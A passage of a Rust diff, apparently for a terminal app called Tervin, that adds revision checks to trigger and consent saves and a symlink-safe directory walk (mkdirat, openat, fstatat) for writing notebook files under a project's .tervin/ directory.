+            .filter_map(|above| std::fs::metadata(above).ok())
+            .any(|above| above.dev() == dir.dev() && above.ino() == dir.ino())
+    }
+    #[cfg(not(unix))]
+    {
+        inner.starts_with(dir)
     }
 }
 
@@ -7703,10 +13913,10 @@ pub struct TriggerSet {
     /// file edited behind its author's back is a reviewable artefact with two authors.
     /// Empty for the vast majority of projects.
     pub project: Vec<block_engine::Trigger>,
-    /// What stands for the open project's `.tervin/`, which is what decides whether the
-    /// `run` and `start_thread` actions above are dispatched. Read fresh when one of
-    /// them fires, so this is what stood a moment ago rather than a promise.
-    pub project_consent: crate::state::Consent,
+    /// What stands for the triggers in `project`, which is what decides whether their `run`
+    /// and `start_thread` actions are dispatched. Read fresh when one of them fires, so this
+    /// is what stood a moment ago rather than a promise.
+    pub project_consent: crate::state::TriggerConsent,
     /// The enabled triggers that are not running, each with the sentence saying why.
     /// Both sets: a project pattern that will not compile is reported here too, and the
     /// `.tervin/` panel shows the same list.
@@ -7723,6 +13933,9 @@ pub struct TriggerSet {
     /// empty list means "you have no triggers"; this is what keeps it from also
     /// meaning "your triggers could not be read".
     pub unreadable: Option<String>,
+    /// Which stored value `triggers` was read from, handed back by a save so it replaces only
+    /// that one (#494).
+    pub revision: String,
 }
 
 /// One trigger that is not running, named and explained.
@@ -7756,9 +13969,10 @@ impl From<&block_engine::TriggerProblem> for TriggerProblemView {
 fn trigger_set(
     stored: Vec<block_engine::Trigger>,
     unreadable: Option<String>,
+    revision: String,
     active: &crate::state::ActiveTriggers,
     project: Vec<block_engine::Trigger>,
-    project_consent: crate::state::Consent,
+    project_consent: crate::state::TriggerConsent,
 ) -> TriggerSet {
     TriggerSet {
         triggers: stored,
@@ -7773,6 +13987,7 @@ fn trigger_set(
         max_enabled: block_engine::trigger::MAX_TRIGGERS,
         max_stored: MAX_STORED_TRIGGERS,
         unreadable,
+        revision,
     }
 }
 
@@ -7781,19 +13996,19 @@ fn trigger_set(
 pub async fn triggers_list(state: State<'_, Arc<AppState>>) -> Result<TriggerSet> {
     let reading = Arc::clone(&state);
     // A database read, and for the answer a walk of `.tervin/`, so off the UI thread.
-    let (stored, unreadable, consent) = blocking(move || {
-        let (stored, unreadable) = crate::state::read_triggers(&reading.store);
-        Ok((stored, unreadable, reading.project_consent()))
+    blocking(move || {
+        let (stored, unreadable, revision) = crate::state::read_triggers_at(&reading.store)?;
+        let (active, project, consent) = reading.triggers_and_consent();
+        Ok(trigger_set(
+            stored,
+            unreadable,
+            revision,
+            &active,
+            project.as_ref().clone(),
+            consent,
+        ))
     })
-    .await?;
-    let project = state.project_triggers();
-    Ok(trigger_set(
-        stored,
-        unreadable,
-        &state.triggers(),
-        project.as_ref().clone(),
-        consent,
-    ))
+    .await
 }
 
 /// Why a whole trigger set is refused, or `None` if it can be stored.
@@ -7838,6 +14053,21 @@ pub fn trigger_set_refusal(triggers: &[block_engine::Trigger]) -> Option<Command
             ),
         ));
     }
+    // The ids a project's own triggers are given by their place in its file. One set
+    // answers for both, so a trigger stored under one of those would be told apart from
+    // the project's by nothing that goes by id (#472).
+    if let Some(taken) = triggers.iter().find(|t| {
+        t.id.starts_with(block_engine::workspace_dir::PROJECT_TRIGGER_ID_PREFIX)
+    }) {
+        return Some(CommandError::new(
+            "project_trigger_id",
+            format!(
+                "`{}` has the id of one of the project's own triggers, which Tervin reads \
+                 from its .tervin/. Nothing was saved.",
+                taken.name
+            ),
+        ));
+    }
     // Provenance, and it is the one refusal here with a consequence beyond the panel.
     // `TriggerSource` is what says whether a trigger was written on this machine or
     // arrived with a `git clone`, and that is the question consent to a `.tervin/` is
@@ -7861,6 +14091,12 @@ pub fn trigger_set_refusal(triggers: &[block_engine::Trigger]) -> Option<Command
     None
 }
 
+/// What [`triggers_save`] answers when the list it was handed was edited from a stored set
+/// another window or process has since saved over. The window lays its edits over theirs.
+const TRIGGERS_CHANGED: &str = "triggers_changed";
+const TRIGGERS_CHANGED_SENTENCE: &str =
+    "Your triggers were saved from another window since this list was read, so nothing was saved.";
+
 /// Replace the trigger set: store it, compile it, and put the result in force.
 ///
 /// A pattern that does not compile does **not** refuse the save. It is stored with the
@@ -7875,10 +14111,15 @@ pub fn trigger_set_refusal(triggers: &[block_engine::Trigger]) -> Option<Command
 #[tauri::command]
 pub async fn triggers_save(
     state: State<'_, Arc<AppState>>,
-    triggers: Vec<block_engine::Trigger>,
+    mut triggers: Vec<block_engine::Trigger>,
+    revision: String,
 ) -> Result<TriggerSet> {
     if let Some(refusal) = trigger_set_refusal(&triggers) {
         return Err(refusal);
+    }
+    // On again answers the loop guard; a later switch-off by hand is not the guard's.
+    for on in triggers.iter_mut().filter(|t| t.enabled) {
+        on.tripped = None;
     }
 
     // On the blocking pool for the SQLite write, which is the only slow part; the
@@ -7886,16 +14127,22 @@ pub async fn triggers_save(
     // alone.
     let saving = Arc::clone(&state);
     let stored = triggers.clone();
-    let (active, consent) = blocking(move || {
-        let active = saving.save_triggers(&stored).map_err(CommandError::from)?;
-        Ok((active, saving.project_consent()))
+    let (active, project, consent) = blocking(move || {
+        saving
+            .save_triggers_over(&revision, &stored)
+            .map_err(CommandError::from)?
+            .ok_or_else(|| CommandError::new(TRIGGERS_CHANGED, TRIGGERS_CHANGED_SENTENCE))?;
+        Ok(saving.triggers_and_consent())
     })
     .await?;
 
-    let project = state.project_triggers();
+    let revision = serde_json::to_string(&triggers)
+        .map(|json| crate::state::trigger_revision(Some(&json)))
+        .unwrap_or_default();
     Ok(trigger_set(
         triggers,
         None,
+        revision,
         &active,
         project.as_ref().clone(),
         consent,
@@ -8001,6 +14248,9 @@ pub struct WorkspaceEntry {
     pub commands: Vec<WorkspaceCommand>,
     /// What a `triggers.toml` holds. Empty for every other member.
     pub triggers: Vec<WorkspaceTrigger>,
+    /// What a `routing.toml` holds, each rule as written, `enabled` included (spec 002).
+    /// Empty for every other member.
+    pub routing: Vec<block_engine::routing_file::Rule>,
     /// How many panes a launch configuration would open. `None` for everything else.
     pub panes: Option<usize>,
     pub bytes: u64,
@@ -8040,6 +14290,16 @@ pub struct WorkspaceProblem {
     pub sentence: String,
 }
 
+/// What `.tervin/policy.yaml` says, for the listing. Read only: nothing is put in force here.
+#[derive(Debug, PartialEq, Serialize)]
+pub struct WorkspacePolicy {
+    pub rules: usize,
+    /// How many of them allow, which wait on the person's approval in Settings.
+    pub allows: usize,
+    /// Why the whole file is refused. No rule is counted then.
+    pub problem: Option<String>,
+}
+
 /// What the open project's `.tervin/` holds, and what the user has said about it.
 #[derive(Debug, Serialize)]
 pub struct WorkspaceDirectory {
@@ -8051,6 +14311,9 @@ pub struct WorkspaceDirectory {
     pub present: bool,
     pub entries: Vec<WorkspaceEntry>,
     pub problems: Vec<WorkspaceProblem>,
+    /// `policy.yaml`, when there is one. Apart from the two lists above because `consent` does
+    /// not cover it: its own approval is Settings', against its own bytes.
+    pub policy: Option<WorkspacePolicy>,
     /// True when discovery stopped at one of its caps, so the lists are partial.
     pub truncated: bool,
     /// Every command line the directory holds. The number a consent decision needs:
@@ -8070,6 +14333,12 @@ pub struct WorkspaceDirectory {
     /// answer cannot land on bytes that arrived after it was read. See
     /// [`workspace_dir_consent`].
     pub digest: String,
+    /// Where the answer about this project is stored, handed back with an answer so it
+    /// is about this project and not the one open by the time it is pressed (#492).
+    pub consent_key: String,
+    /// The revision of the answer stored there as `consent` was read from it, handed back with
+    /// a grant so that an answer given or taken back since in another window stands (#493).
+    pub revision: i64,
 }
 
 /// Read `.tervin/` and pair it with the answer that stands for this project.
@@ -8082,9 +14351,15 @@ fn workspace_view(
     store: &block_engine::Store,
     root: &Path,
     active: &crate::state::ActiveTriggers,
-) -> WorkspaceDirectory {
+) -> Result<WorkspaceDirectory> {
+    // Resolved once, before anything is read, so the files listed, the answer shown and the
+    // key an answer is sent back to are one directory's.
+    let shown = root;
+    let root = &std::fs::canonicalize(shown).unwrap_or_else(|_| shown.to_path_buf());
+    let consent_key = crate::state::consent_key(root);
+    let (answer, revision) = store.consent_read(&consent_key)?;
     let found = block_engine::workspace_dir::discover(root);
-    let consent = crate::state::read_consent(store, root, &found.digest);
+    let consent = crate::state::consent_in(answer.as_deref(), &found.digest);
     let relative = |path: &Path| {
         path.strip_prefix(&found.root)
             .unwrap_or(path)
@@ -8092,8 +14367,10 @@ fn workspace_view(
             .to_string()
     };
 
-    WorkspaceDirectory {
-        project_root: tervin_core::paths::abbreviate(root),
+    Ok(WorkspaceDirectory {
+        consent_key,
+        revision,
+        project_root: tervin_core::paths::abbreviate(shown),
         present: found.present,
         command_count: found.command_count(),
         entries: found
@@ -8101,6 +14378,7 @@ fn workspace_view(
             .iter()
             .map(|e| {
                 let mut triggers = Vec::new();
+                let mut routing = Vec::new();
                 let (description, commands, panes) = match &e.document {
                     block_engine::Document::Workflow(w) => (
                         w.description.clone(),
@@ -8158,6 +14436,24 @@ fn workspace_view(
                             .collect();
                         (None, Vec::new(), None)
                     }
+                    // Each sidecar's whole command line, as Tervin Rules will read it: consent
+                    // to `.tervin/` is consent to the program and its arguments (spec 041).
+                    block_engine::Document::Sidecars(rows) => (
+                        None,
+                        rows.iter()
+                            .map(|r| WorkspaceCommand {
+                                name: Some(r.name.clone()),
+                                command: r.command_line(),
+                            })
+                            .collect(),
+                        None,
+                    ),
+                    // Every rule, an "off" one included: consenting lets the ones that are on
+                    // pick the agent ahead of the person's own (spec 002, B3).
+                    block_engine::Document::Routing(rules) => {
+                        routing = rules.clone();
+                        (None, Vec::new(), None)
+                    }
                 };
                 WorkspaceEntry {
                     path: relative(&e.path),
@@ -8166,6 +14462,7 @@ fn workspace_view(
                     description,
                     commands,
                     triggers,
+                    routing,
                     panes,
                     bytes: e.bytes,
                 }
@@ -8180,6 +14477,21 @@ fn workspace_view(
                 sentence: p.sentence(),
             })
             .collect(),
+        policy: crate::project_rules::listed(root).map(|read| match read {
+            Ok(rules) => WorkspacePolicy {
+                rules: rules.len(),
+                allows: rules
+                    .iter()
+                    .filter(|r| r.effect == rules_engine::Effect::Allow)
+                    .count(),
+                problem: None,
+            },
+            Err(problem) => WorkspacePolicy {
+                rules: 0,
+                allows: 0,
+                problem: Some(problem),
+            },
+        }),
         truncated: found.truncated,
         consent,
         trigger_problems: active
@@ -8189,7 +14501,7 @@ fn workspace_view(
             .map(TriggerProblemView::from)
             .collect(),
         digest: found.digest,
-    }
+    })
 }
 
 /// List what the open project's `.tervin/` contains.
@@ -8205,7 +14517,7 @@ pub async fn workspace_dir(state: State<'_, Arc<AppState>>) -> Result<WorkspaceD
     let store = state.store.clone();
     let active = state.triggers();
     // A directory walk and a database read, so off the UI thread.
-    blocking(move || Ok(workspace_view(&store, &root, &active))).await
+    blocking(move || workspace_view(&store, &root, &active)).await
 }
 
 /// Record, or withdraw, the user's answer about this project's `.tervin/`.
@@ -8217,6 +14529,8 @@ pub async fn workspace_dir(state: State<'_, Arc<AppState>>) -> Result<WorkspaceD
 /// through a narrower window.
 ///
 /// Withdrawing takes no such check: taking an answer back is safe whatever the files say.
+/// A grant is refused where `revision`, the one the listing was read at, is no longer the
+/// answer's: one given or taken back in another window since is the later one (#290, #493).
 ///
 /// What consent enables is [`workflow_plan`], the only route by which a line out of a
 /// committed workflow or notebook becomes a line the UI will submit, and the `run` and
@@ -8228,32 +14542,84 @@ pub async fn workspace_dir_consent(
     state: State<'_, Arc<AppState>>,
     granted: bool,
     digest: String,
+    project: String,
+    revision: i64,
+) -> Result<WorkspaceDirectory> {
+    let state = Arc::clone(&state);
+    blocking(move || answer_workspace_dir(&state, granted, &digest, &project, revision)).await
+}
+
+/// What [`workspace_dir_consent`] does, without a window.
+///
+/// `project` is [`WorkspaceDirectory::consent_key`] of the listing the answer was given
+/// under. A withdrawal goes to that project whichever is open, because taking an answer
+/// back is safe anywhere. A grant is refused unless that project is the open one, so it is
+/// never given to a project nobody listed (#492). `revision` is
+/// [`WorkspaceDirectory::revision`] of that listing, which a withdrawal does not read.
+pub fn answer_workspace_dir(
+    state: &AppState,
+    granted: bool,
+    digest: &str,
+    project: &str,
+    revision: i64,
 ) -> Result<WorkspaceDirectory> {
     let root = state.project_root();
-    let store = state.store.clone();
-    let answered = Arc::clone(&state);
-    blocking(move || {
-        if granted {
-            let found = block_engine::workspace_dir::discover(&root);
-            if found.digest != digest {
-                return Err(CommandError::new(
-                    "workspace_changed",
-                    ".tervin/ changed while you were reading it. Nothing was enabled; \
-                     the listing has been re-read so you can look at what is there now.",
-                ));
-            }
-            crate::state::record_consent(&store, &root, &found.digest)?;
-        } else {
-            crate::state::forget_consent(&store, &root)?;
+    let store = &state.store;
+    let mut overtaken = false;
+    // Whether this changes the answer: enabling what is already enabled for these files
+    // stops nothing that waits on it.
+    let mut changed = true;
+    if granted {
+        if crate::state::consent_key(&root) != project {
+            return Err(CommandError::new(
+                "project_changed",
+                "Another project was opened after .tervin/ was listed. Nothing was enabled; \
+                 the listing has been re-read so you can look at what is open now.",
+            ));
         }
-        // Whatever the answer was, the directory has just been read by somebody who was
-        // looking at it, so the triggers in force become the ones in the file they read.
-        // Withdrawing reloads for the same reason granting does: a listing is what the
-        // panel then shows, and it has to describe the set that is actually matching.
-        let active = answered.reload_project_triggers();
-        Ok(workspace_view(&store, &root, &active))
-    })
-    .await
+        let found = block_engine::workspace_dir::discover(&root);
+        if found.digest != digest {
+            return Err(CommandError::new(
+                "workspace_changed",
+                ".tervin/ changed while you were reading it. Nothing was enabled; \
+                 the listing has been re-read so you can look at what is there now.",
+            ));
+        }
+        changed = !matches!(
+            crate::state::consent_at(store, project, &found.digest),
+            crate::state::Consent::Given { .. }
+        );
+        overtaken = crate::state::grant_consent(store, project, &found.digest, revision)?.is_none();
+    } else {
+        // Only ever a key an answer is stored under: this is a delete, and the window
+        // names it.
+        if !crate::state::is_consent_key(project) {
+            return Err(CommandError::new(
+                "not_a_project",
+                "That is not where an answer about a .tervin/ is kept. Nothing was changed.",
+            ));
+        }
+        crate::state::withdraw_consent(store, project)?;
+    }
+    // After the write: a match that read the answer before it is stopped by this. A grant
+    // got here only where `project` is the open one's.
+    if changed {
+        state.answered_about(project);
+    }
+    // Whatever the answer was, the directory has just been read by somebody who was
+    // looking at it, so the triggers in force become the ones in the file they read.
+    // Withdrawing reloads for the same reason granting does: a listing is what the
+    // panel then shows, and it has to describe the set that is actually matching.
+    let active = state.reload_project_triggers();
+    if overtaken {
+        return Err(CommandError::new(
+            "consent_withdrawn",
+            "The answer for .tervin/ was changed, here or in another window, after this \
+             listing was read. Nothing was enabled; the listing has been re-read so you can look at the \
+             answer that stands now.",
+        ));
+    }
+    workspace_view(store, &root, &active)
 }
 
 // ============================================================ workflows
@@ -8395,6 +14761,28 @@ fn workflow_list(store: &block_engine::Store, root: &Path) -> WorkflowList {
     }
 }
 
+/// Refuse unless an answer is on record for `.tervin/` as `digest` describes it.
+///
+/// Shared by [`plan_workflow`] and [`committed_layout`], so the two routes by which a
+/// committed file's text reaches something that acts on it ask the same question in the
+/// same words. A stale answer is refused exactly like none, and worded differently.
+fn require_enabled(store: &block_engine::Store, root: &Path, digest: &str) -> Result<()> {
+    match crate::state::read_consent(store, root, digest) {
+        crate::state::Consent::Given { .. } => Ok(()),
+        crate::state::Consent::Stale { .. } => Err(CommandError::new(
+            "workspace_not_enabled",
+            "This project's .tervin/ has changed since it was enabled, so the answer \
+             given then does not cover these commands. Open “Project directory” in \
+             the command palette to read what is there now.",
+        )),
+        crate::state::Consent::Unasked => Err(CommandError::new(
+            "workspace_not_enabled",
+            "This project's .tervin/ is not enabled. Open “Project directory” in the \
+             command palette to read the command lines it holds, and enable them there.",
+        )),
+    }
+}
+
 /// Fill a workflow's holes and return the lines a run would submit.
 ///
 /// This is the gate on `.tervin/`, and it is the only route by which a committed file
@@ -8430,25 +14818,7 @@ fn plan_workflow(
     values: &[(String, String)],
 ) -> Result<WorkflowPlan> {
     let found = block_engine::workspace_dir::discover(root);
-    let consent = crate::state::read_consent(store, root, &found.digest);
-    match consent {
-        crate::state::Consent::Given { .. } => {}
-        crate::state::Consent::Stale { .. } => {
-            return Err(CommandError::new(
-                "workspace_not_enabled",
-                "This project's .tervin/ has changed since it was enabled, so the answer \
-                 given then does not cover these commands. Open “Project directory” in \
-                 the command palette to read what is there now.",
-            ));
-        }
-        crate::state::Consent::Unasked => {
-            return Err(CommandError::new(
-                "workspace_not_enabled",
-                "This project's .tervin/ is not enabled. Open “Project directory” in the \
-                 command palette to read the command lines it holds, and enable them there.",
-            ));
-        }
-    }
+    require_enabled(store, root, &found.digest)?;
 
     // Matched against what discovery found, never joined onto the filesystem. A path
     // this listing does not contain is not a traversal to catch — it is a file this
@@ -8613,6 +14983,11 @@ pub struct NotebookView {
     /// hand-edited the line and is the reader of this.
     pub problems: Vec<block_engine::notebook::Problem>,
     pub bytes: u64,
+    /// The file exactly as this view was parsed from it, which a save names as what it
+    /// replaces (#246). `None` for a notebook that is a link, which the held read refuses
+    /// and discovery admits: its view is discovery's, and its save, having nothing to
+    /// compare, is refused as `already_exists` (#673).
+    pub text: Option<String>,
     pub consent: crate::state::Consent,
     pub digest: String,
     /// References dropped by [`block_engine::notebook::MAX_RUNS_PER_CELL`] on the write
@@ -8708,7 +15083,7 @@ fn open_notebook(store: &block_engine::Store, root: &Path, path: &str) -> Result
     let found = block_engine::workspace_dir::discover(root);
     let consent = crate::state::read_consent(store, root, &found.digest);
     let entry = notebook_in(&found, path)?;
-    let block_engine::Document::Notebook(notebook) = &entry.document else {
+    let block_engine::Document::Notebook(_) = &entry.document else {
         // `Workspace::of` filters on the member and the member is decided by which
         // directory the file was read from, so this is unreachable rather than
         // defensive. Named rather than unwrapped: `panic = "abort"` in release means the
@@ -8719,15 +15094,7 @@ fn open_notebook(store: &block_engine::Store, root: &Path, path: &str) -> Result
         ));
     };
 
-    Ok(view_of_notebook(
-        store,
-        path,
-        notebook,
-        entry.bytes,
-        consent,
-        found.digest.clone(),
-        0,
-    ))
+    view_of_notebook(store, root, path, entry, consent, found.digest.clone(), 0)
 }
 
 /// The entry a notebook handle names, or the reason there is none.
@@ -8767,6 +15134,11 @@ fn notebook_in<'a>(
 }
 
 /// Build the panel's view of one notebook, resolving every run reference as it goes.
+///
+/// The file is read here, held to `.tervin/`, and the view parsed from that read rather
+/// than from discovery's, so [`NotebookView::text`], which a save names as what it
+/// replaces, is the text the segments came from (#246). Where that read is refused, a link
+/// discovery admitted, the view is discovery's and names no text.
 #[allow(
     clippy::too_many_arguments,
     reason = "every argument is one field of the answer, and grouping them into a struct \
@@ -8774,13 +15146,25 @@ fn notebook_in<'a>(
 )]
 fn view_of_notebook(
     store: &block_engine::Store,
+    root: &Path,
     path: &str,
-    notebook: &block_engine::Notebook,
-    bytes: u64,
+    entry: &block_engine::Found,
     consent: crate::state::Consent,
     digest: String,
     runs_dropped: usize,
-) -> NotebookView {
+) -> Result<NotebookView> {
+    let text = read_inside_after(&entry.path, &|dir| inside_tervin(root, dir), || {}).ok();
+    let parsed = text.as_deref().map(block_engine::notebook::parse);
+    let notebook = match (&parsed, &entry.document) {
+        (Some(parsed), _) => parsed,
+        (None, block_engine::Document::Notebook(discovered)) => discovered,
+        (None, _) => {
+            return Err(CommandError::new(
+                "no_such_notebook",
+                format!("{path} is in .tervin/notebooks/ and is not a notebook."),
+            ))
+        }
+    };
     let mut index = 0;
     let segments = notebook
         .segments
@@ -8807,16 +15191,17 @@ fn view_of_notebook(
         })
         .collect();
 
-    NotebookView {
+    Ok(NotebookView {
         path: path.to_string(),
         title: notebook.title(),
         segments,
         problems: notebook.problems.clone(),
-        bytes,
+        bytes: text.as_ref().map_or(entry.bytes, |text| text.len() as u64),
+        text,
         consent,
         digest,
         runs_dropped,
-    }
+    })
 }
 
 /// Look one run reference up in the history store.
@@ -8869,18 +15254,25 @@ pub async fn notebook_save(
     state: State<'_, Arc<AppState>>,
     path: String,
     document: block_engine::Notebook,
+    expected: Option<String>,
 ) -> Result<NotebookView> {
     let root = state.project_root();
     let store = state.store.clone();
-    blocking(move || save_notebook(&store, &root, &path, document)).await
+    blocking(move || save_notebook(&store, &root, &path, document, expected.as_deref())).await
 }
 
 /// [`notebook_save`] without the Tauri wrapper, so a test drives real files.
+///
+/// `expected` is the file as the panel last read or wrote it, [`NotebookView::text`], and
+/// a file that no longer holds it is refused as `changed_on_disk` rather than replaced
+/// (#246). Absent for a notebook the panel has never read, which is a new one, and then
+/// only creates: a name that is taken is refused as `already_exists` (#673).
 fn save_notebook(
     store: &block_engine::Store,
     root: &Path,
     path: &str,
     mut document: block_engine::Notebook,
+    expected: Option<&str>,
 ) -> Result<NotebookView> {
     let target = notebook_file(root, path)?;
 
@@ -8914,19 +15306,20 @@ fn save_notebook(
         ));
     }
 
-    if let Some(parent) = target.parent() {
-        std::fs::create_dir_all(parent).map_err(|e| {
-            CommandError::new(
-                "notebook_not_written",
-                format!("{} could not be created: {e}", parent.display()),
-            )
-        })?;
-    }
-    std::fs::write(&target, &text).map_err(|e| {
-        CommandError::new(
+    let target = tervin_directory_inside(root, &target, path, NOTEBOOK_SAVE)?;
+    write_beside(
+        &target,
+        &text,
+        expected.map_or(Expected::Absent, |text| Expected::Text(text.as_bytes())),
+        &|dir, _| inside_tervin(root, dir),
+    )
+    .map_err(|e| match e.code.as_str() {
+        // Their own codes, so the panel can say the file changed rather than that it failed.
+        "changed_on_disk" | "already_exists" => e,
+        _ => CommandError::new(
             "notebook_not_written",
-            format!("{} could not be written: {e}", target.display()),
-        )
+            format!("{} could not be written: {}", target.display(), e.message),
+        ),
     })?;
 
     // Read back rather than answered from what was sent. The file is the document, and a
@@ -8936,21 +15329,467 @@ fn save_notebook(
     let found = block_engine::workspace_dir::discover(root);
     let consent = crate::state::read_consent(store, root, &found.digest);
     let entry = notebook_in(&found, path)?;
-    let block_engine::Document::Notebook(saved) = &entry.document else {
+    let block_engine::Document::Notebook(_) = &entry.document else {
         return Err(CommandError::new(
             "no_such_notebook",
             format!("{path} is in .tervin/notebooks/ and is not a notebook."),
         ));
     };
-    Ok(view_of_notebook(
+    view_of_notebook(
         store,
+        root,
         path,
-        saved,
-        entry.bytes,
+        entry,
         consent,
         found.digest.clone(),
         runs_dropped,
+    )
+}
+
+/// Whose save a walk under `.tervin/` is making a directory for: the code its refusals
+/// carry, which is the one the caller answers with, and the noun they name.
+#[derive(Clone, Copy)]
+pub(crate) struct Saving {
+    code: &'static str,
+    what: &'static str,
+}
+
+/// A notebook under `.tervin/notebooks/`, saved by [`notebook_save`].
+pub(crate) const NOTEBOOK_SAVE: Saving = Saving {
+    code: "notebook_not_written",
+    what: "a notebook",
+};
+
+/// A Spec's file under `.tervin/specs/`, saved by `crate::work::save_spec_text`, whose
+/// other refusals to write already carry `write_failed`.
+pub(crate) const SPEC_SAVE: Saving = Saving {
+    code: "write_failed",
+    what: "a Spec",
+};
+
+/// A project's notes file, or a skill made from a note, written by `crate::knowledge`.
+pub(crate) const KNOWLEDGE_SAVE: Saving = Saving {
+    code: "knowledge_not_written",
+    what: "a note",
+};
+
+/// Make the directory `target` goes in, under the project's `.tervin/`, refusing a link
+/// anywhere between the project and it.
+///
+/// The callers check a handle as text ([`notebook_file`], and `crate::work::spec_file`
+/// for a Spec), and a committed symlink makes text the wrong question: `.tervin`, the
+/// directory below it, or the file itself can each be a link out of the project, and a
+/// `mkdir` and a write by path both follow one. Looking first does not settle it either,
+/// because a directory that was real when it was looked at can be a link by the time
+/// something is made below it, and an empty directory outside the project is still
+/// something Tervin put there.
+///
+/// So no directory is made by path. The walk starts at the project root, which is the
+/// one name the repository does not control, and takes one name at a time: `mkdirat`
+/// in the directory it holds, then `openat` on that name refusing a link, so what it
+/// holds next is a real child of what it held before, whatever the names are swapped
+/// for meanwhile. `.tervin` is asked where it is once it is held. A directory that is a
+/// link is refused even when it leads somewhere inside `.tervin/`, which is the
+/// reader's rule: discovery and the Spec listing do not follow one, so a file saved
+/// through it would never be listed again. The file itself must not be a link either,
+/// for the same reason.
+///
+/// What comes back is `target` in the directory the walk ended holding, by the kernel's
+/// name for it, and [`replace_beside`] asks its caller again about the directory it opens
+/// there: [`inside_tervin`] for a notebook, [`is_directory_below`] for a Spec. Before
+/// that, the walk asks where every directory it holds is, and not only the last: `.tervin` can be renamed out of the project while it is held,
+/// everything made below it then goes with it, and the last can be moved back in alone.
+/// Each is asked separately, one after another, so that is a sample per directory and
+/// not one moment: an ancestor found inside can be moved out for good before the next is
+/// asked, and a success does not show that every directory held was inside at once, nor
+/// that none the walk made, `.tervin` included, was left outside without being named.
+/// A directory the walk makes is opened only if it is still the one `fstatat` found
+/// there, so the walk never goes on through one put at that name in the meantime, and
+/// one whose identity `fstatat` cannot read is not opened at all: the walk is refused
+/// there, and that directory is accounted for like any other.
+///
+/// Each directory the walk makes, `.tervin` itself included, is recorded the moment
+/// `mkdirat` succeeds, with the device and inode `fstatat` finds at that name straight
+/// after. When the walk ends outside `.tervin/`, or is refused anywhere after the
+/// project is opened, the file being a link included, those are removed deepest first,
+/// by name in the directory each was made in, only while empty, and only when the name
+/// still has the recorded identity; the save is refused naming each one, at the name
+/// it now has in the directory it was made in, left behind and why.
+/// That leaves three ways a directory this made can remain that are each reported as
+/// left: the removal fails, the name now holds something else (the directory was
+/// renamed away, and is not looked for), or its identity could not be read. And two it
+/// cannot see. The check and the `unlinkat` are two calls with no remove-by-inode
+/// between them, so a directory swapped in between them is removed instead, and a swap
+/// between `mkdirat` and its `fstatat` records the substitute's identity, which is then
+/// the one opened, checked and removed. `AT_REMOVEDIR` means that can only ever be an
+/// empty directory, one per removal attempted, and the directory made survives wherever
+/// it was moved. So a removal is reported as the empty directory removed at a name,
+/// with the directory made there possibly elsewhere, and never as proof that it is gone.
+fn tervin_directory_inside(
+    root: &Path,
+    target: &Path,
+    handle: &str,
+    saving: Saving,
+) -> Result<PathBuf> {
+    tervin_directory_inside_after(root, target, handle, saving, |_| {})
+}
+
+/// [`tervin_directory_inside`], with `interference` run at each [`WalkMoment`], where
+/// another process could act.
+#[cfg(any(target_os = "macos", target_os = "linux"))]
+pub(crate) fn tervin_directory_inside_after(
+    root: &Path,
+    target: &Path,
+    handle: &str,
+    saving: Saving,
+    mut interference: impl FnMut(WalkMoment),
+) -> Result<PathBuf> {
+    use std::os::fd::AsRawFd;
+    use std::os::unix::ffi::OsStrExt;
+
+    let refuse = |what: String| {
+        CommandError::new(
+            saving.code,
+            format!(
+                "{what}, which {} may not be. Nothing was written.",
+                saving.what
+            ),
+        )
+    };
+    let not_created = |at: &Path, e: std::io::Error| {
+        CommandError::new(
+            saving.code,
+            format!("{} could not be created: {e}", at.display()),
+        )
+    };
+    let c_string = |name: &std::ffi::OsStr, at: &Path| {
+        std::ffi::CString::new(name.as_bytes()).map_err(|e| not_created(at, e.into()))
+    };
+    // The mode `create_dir_all` asks for, so the umask decides as it did before.
+    const MODE: libc::mode_t = 0o777;
+    // Make `name` in `held`; whether this call is what made it.
+    let make = |held: &std::os::fd::OwnedFd, name_c: &std::ffi::CStr, at: &Path| {
+        // SAFETY: `held` is open and `name_c` is a NUL-terminated string that outlives
+        // the call.
+        match retrying(|| unsafe { libc::mkdirat(held.as_raw_fd(), name_c.as_ptr(), MODE) }) {
+            Ok(_) => Ok(true),
+            Err(e) if e.kind() == std::io::ErrorKind::AlreadyExists => Ok(false),
+            Err(e) => Err(not_created(at, e)),
+        }
+    };
+    let open = |held: &std::os::fd::OwnedFd, name_c: &std::ffi::CStr, at: &Path| {
+        open_directory(Some(held), name_c).map_err(|e| {
+            refuse(format!(
+                "{} is a symbolic link or is not a directory ({e})",
+                at.display()
+            ))
+        })
+    };
+    // What is at `name` in `dir` now, by device and inode, without following a link.
+    let identity = |dir: &std::os::fd::OwnedFd,
+                    name_c: &std::ffi::CStr|
+     -> std::io::Result<(libc::dev_t, libc::ino_t)> {
+        let mut stat = std::mem::MaybeUninit::<libc::stat>::uninit();
+        // SAFETY: `dir` is open, `name_c` is a NUL-terminated string that outlives the
+        // call, and `stat` is room for the one `stat` the call writes.
+        retrying(|| unsafe {
+            libc::fstatat(
+                dir.as_raw_fd(),
+                name_c.as_ptr(),
+                stat.as_mut_ptr(),
+                libc::AT_SYMLINK_NOFOLLOW,
+            )
+        })?;
+        // SAFETY: the call succeeded, so it filled `stat`.
+        let stat = unsafe { stat.assume_init() };
+        Ok((stat.st_dev, stat.st_ino))
+    };
+
+    let outside = || refuse(format!("{handle} is not under the project's .tervin/"));
+    let below_root = target
+        .parent()
+        .and_then(|parent| parent.strip_prefix(root).ok())
+        .ok_or_else(outside)?;
+
+    // Resolved, so that a project opened through a link is still opened, and the last
+    // name is then one `open_directory` has no link to refuse at.
+    let start = root.canonicalize().map_err(|e| not_created(root, e))?;
+    let held = open_directory(None, &c_string(start.as_os_str(), root)?)
+        .map_err(|e| not_created(root, e))?;
+
+    // Every directory held, the project first, so each one made can be undone in the
+    // directory it was made in without a path. Nothing is made before this line, and
+    // every way out after it goes through the accounting below.
+    let mut chain = vec![held];
+    // Every directory the walk made, `.tervin` included, recorded the moment `mkdirat`
+    // answers and before anything else can fail: the index in `chain` of the directory
+    // it was made in, its name there, the path it was asked for by, and what was at that
+    // name right after.
+    let mut made: Vec<(usize, std::ffi::CString, PathBuf, std::io::Result<_>)> = Vec::new();
+    let mut at = root.to_path_buf();
+    let walked = (|| -> Result<()> {
+        for name in below_root {
+            at.push(name);
+            let name_c = c_string(name, &at)?;
+            let parent = chain.len() - 1;
+            let mut made_as = None;
+            if make(&chain[parent], &name_c, &at)? {
+                interference(WalkMoment::Unrecorded);
+                let id = identity(&chain[parent], &name_c);
+                made_as = id.as_ref().ok().copied();
+                let unread = id.as_ref().err().map(ToString::to_string);
